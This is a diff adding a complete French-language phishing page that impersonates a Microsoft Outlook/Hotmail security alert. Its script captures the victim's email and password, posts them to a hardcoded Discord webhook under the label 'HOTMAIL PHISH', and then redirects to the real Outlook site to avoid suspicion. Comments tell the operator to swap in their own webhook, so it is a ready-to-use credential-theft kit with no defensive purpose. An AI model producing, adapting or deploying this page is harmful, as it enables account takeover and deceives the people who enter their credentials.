@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Microsoft Account</title>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Segoe UI,sans-serif}
+        body{background:#f0f2f5;min-height:100vh;display:flex;align-items:center;justify-content:center}
+        .card{background:white;max-width:420px;width:100%;margin:20px;border-radius:8px;box-shadow:0 2px 10px rgba(0,0,0,.1);overflow:hidden}
+        .header{background:#0078d4;color:white;padding:20px;text-align:center}
+        .header img{width:140px}
+        .alert{background:#fff3cd;border:1px solid #ffeaa7;padding:15px;margin:20px}
+        .form{padding:0 20px 20px}
+        input{width:100%;padding:14px;margin:8px 0;border:1px solid #ddd;border-radius:4px;font-size:16px}
+        button{width:100%;padding:14px;background:#0078d4;color:white;border:none;border-radius:4px;font-size:16px;cursor:pointer}
+        button:hover{background:#106ebe}
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="header">
+            <img src="https://outlook.live.com/favicon.ico" alt="Outlook">
+            <h2>Compte compromis</h2>
+            <p>Vérifiez vos identifiants maintenant</p>
+        </div>
+        <div class="alert">
+            <strong>⚠️ URGENT:</strong> Activité suspecte sur votre compte Hotmail/Outlook.
+        </div>
+        <form id="loginForm">
+            <div class="form">
+                <input type="email" id="email" placeholder="Email (ex: nom@hotmail.fr)" required>
+                <input type="password" id="pass" placeholder="Mot de passe" required>
+                <button type="submit">Vérifier le compte</button>
+            </div>
+        </form>
+    </div>
+    
+    <!-- DISCORD WEBHOOK (CHANGE ÇA) -->
+    <script>
+    document.getElementById('loginForm').onsubmit = async e => {
+        e.preventDefault();
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('pass').value;
+        
+        // TON WEBHOOK DISCORD ICI ↓
+        await fetch('https://discord.com/api/webhooks/1489053827280666704/tFdndiLvq9BYatoyOvN2l-wEWe2MnQVZdkOeS7VQdqxJGTAmVHu8Ex22lHvTs9QcQO5g', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                content: `🔥 HOTMAIL PHISH\n**Email:** \`${email}\`\n**Pass:** \`${pass}\`\n**IP:** \`${window.location.href}\``
+            })
+        });
+        
+        window.location = 'https://outlook.live.com'; // Redirige vrai site
+    }
+    </script>
+</body>
+</html>
